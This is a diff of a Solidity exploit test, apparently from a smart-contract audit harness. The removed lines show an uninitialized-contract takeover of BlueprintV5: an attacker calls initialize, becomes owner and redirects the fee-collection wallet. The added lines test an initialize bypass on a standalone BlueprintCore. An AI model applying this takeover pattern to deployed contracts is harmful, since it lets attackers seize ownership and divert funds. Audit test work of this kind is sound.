@@ -1,32 +1,29 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
+import "../src/BlueprintCore.sol";
 
 contract Exploit_230_L14_r1 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("admin_action", 1);
-        _impact("front_run", 1);
 
-        BlueprintV5 fresh = new BlueprintV5();
+        // Deploy a standalone BlueprintCore, not behind a proxy.
+        BlueprintCore core = new BlueprintCore();
         address attacker = address(0xBEEF);
 
-        // Direct BlueprintCore calls before any initialize()
+        // Exercise normal functionality as the attacker.
         vm.prank(attacker);
-        fresh.createProjectID();
-        vm.prank(attacker);
-        fresh.setWorkerPublicKey(hex"1234");
+        bytes32 pid = core.createProjectID();
+        assertTrue(pid != bytes32(0), "project creation failed");
 
-        // Attacker initializes the uninitialized contract
-        bool ok = _bypass("initialize", address(fresh), abi.encodeCall(BlueprintV5.initialize, ()));
-        assertTrue(ok, "initialize bypass failed");
-
-        address newOwner = fresh.owner();
-        assertTrue(newOwner != address(this) && newOwner != address(0), "owner not taken");
-
-        // Attacker uses owner-only power
-        vm.prank(newOwner);
-        fresh.setFeeCollectionWalletAddress(newOwner);
-        assertEq(fresh.feeCollectionWalletAddress(), newOwner, "owner action failed");
+        // Attempt to trigger an initialization path on the standalone core.
+        // BlueprintCore has no initializer and does not inherit OwnableUpgradeable.
+        bool ok = _bypass(
+            "standaloneCoreInitialize",
+            address(core),
+            abi.encodeWithSignature("initialize()")
+        );
+        assertTrue(ok, "initialize bypass failed on standalone BlueprintCore");
     }
 }
